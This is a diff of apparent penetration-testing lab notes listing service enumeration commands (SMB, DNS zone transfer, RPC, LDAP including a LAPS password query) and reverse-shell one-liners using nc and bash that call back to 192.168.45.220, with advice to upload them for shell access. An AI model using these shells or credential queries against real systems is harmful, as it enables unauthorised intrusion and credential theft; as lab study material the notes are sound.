@@ -32,9 +32,14 @@ ftp via anonymouse
 - -- e.g 
                       “product-control” file:       `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|bash -i 2>&1|nc 192.168.45.220 1234 > /tmp/f`
                       “web-control” file:        ` nc -e /bin/sh 192.168.45.220 1235`
-smb 
---> find share folders or user list 
 
+    
+53/port dns:
+- `dig axfr @<DNS_IP>`
+
+139, 445/port SMB:
+- `enum4linux $IP`
+- `nmap -script smb-vuln* -p 139,445 -oN smb-vuln-scan $IP`
 ```
 ### check share folders
 crackmapexec smb 192.168.50.242 --shares
@@ -44,18 +49,6 @@ enum4linux -a target_ip
 smbmap  -H <URL or IP>      //to show share dir list as anonymous user (e..g smbmap -u jsmith -p password1 -d workgroup -H 192.168.0.1)
 smbclient //active.htb/Replication  (access a share dir as anonymous user)
 ```
-- if we can login, try upload a reverse file 
--  we can also upload files with the same file name as we've known and see if we can get reverse shell from the target
-- -- e.g 
-                      product-control:      ` rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|bash -i 2>&1|nc 192.168.45.220 1234 > /tmp/f`
-                      web-control:         `nc -e /bin/sh 192.168.45.220 1235`
-    
-53/port dns:
-- `dig axfr @<DNS_IP>`
-
-139, 445/port SMB:
-- `enum4linux $IP`
-- `nmap -script smb-vuln* -p 139,445 -oN smb-vuln-scan $IP`
 
 rpc ports:
 - `rpcclient -U '' -N 192.168.241.175` and input"enumdomusers"
@@ -64,6 +57,13 @@ rpc ports:
 - `ldapsearch -H ldap://192.168.241.122  -x -s base namingcontexts `
 - `ldapsearch -H ldap://192.168.241.122 -x -b"DC=hutch,DC=offsec"`
 - `ldapsearch -x -H ldap://192.168.241.122 -D 'hutch\username' -w 'password' -b 'dc=hutch,dc=offsec' "(ms-MCS-AdmPwd=*)" ms-MCS-AdmPwd`
+
+After login to SMB or FTP
+- try upload a reverse file 
+-  we can also upload files with the same file name as we've known and see if we can get reverse shell from the target
+- -- e.g 
+                      product-control:      ` rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|bash -i 2>&1|nc 192.168.45.220 1234 > /tmp/f`
+                      web-control:         `nc -e /bin/sh 192.168.45.220 1235`
 
 google for exploit
 - e.g. How to exploit port 6667
